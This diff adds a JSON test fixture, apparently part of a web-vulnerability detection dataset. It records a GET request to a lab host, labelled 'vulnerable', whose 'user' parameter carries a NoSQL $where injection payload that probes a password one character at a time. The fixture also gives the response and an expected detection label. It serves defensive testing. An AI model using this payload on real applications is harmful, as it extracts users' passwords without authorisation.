@@ -1,0 +1,30 @@
+{
+  "id": "NOSQLI-V005",
+  "family": "nosql_injection",
+  "label": "vulnerable",
+  "reference": "PortSwigger lab: Exploiting NoSQL injection to extract data",
+  "description": "$where condition on this.password evaluated in a user lookup",
+  "transaction": {
+    "request": {
+      "method": "GET",
+      "url": "http://lab.local/user/lookup?user=wiener%27%20%26%26%20this.password%5B0%5D%20%3D%3D%20%27a%27%20%7C%7C%20%27a%27%3D%3D%27b",
+      "headers": {
+        "Host": "lab.local"
+      },
+      "body": null,
+      "parameters": {
+        "user": "wiener' && this.password[0] == 'a' || 'a'=='b"
+      }
+    },
+    "response": {
+      "status_code": 200,
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"username\": \"wiener\", \"email\": \"wiener@lab.local\", \"role\": \"user\"}"
+    }
+  },
+  "expected": [
+    "NoSQL JavaScript injection payload accepted (unverified)"
+  ]
+}
